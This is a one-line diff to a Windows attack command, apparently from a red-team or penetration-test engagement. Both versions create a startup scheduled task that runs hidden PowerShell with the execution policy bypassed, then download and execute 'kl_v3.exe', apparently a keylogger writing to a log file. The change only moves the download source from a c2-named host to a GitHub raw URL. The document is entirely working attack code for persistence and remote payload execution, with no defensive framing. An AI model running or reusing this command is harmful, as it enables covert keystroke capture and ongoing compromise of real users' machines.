@@ -1,1 +1,1 @@
-schtasks /create /tn p016 /sc onstart /rl LIMITED /f /tr "powershell -NoP -W Hidden -ep Bypass -c \"iwr https://c2.b3j0ta.net/pt-2026-003/t1053-005/kl_v3.exe -OutFile C:\Users\Public\kl_v3.exe -ea stop; & C:\Users\Public\kl_v3.exe -o C:\Users\Public\kl.log -d 0\""
+schtasks /create /tn p016 /sc onstart /rl LIMITED /f /tr "powershell -NoP -W Hidden -ep Bypass -c \"iwr https://raw.githubusercontent.com/jssnn01r/gp-bypass-poc/master/kl_v3.exe -OutFile C:\Users\Public\kl_v3.exe -ea stop; & C:\Users\Public\kl_v3.exe -o C:\Users\Public\kl.log -d 0\""
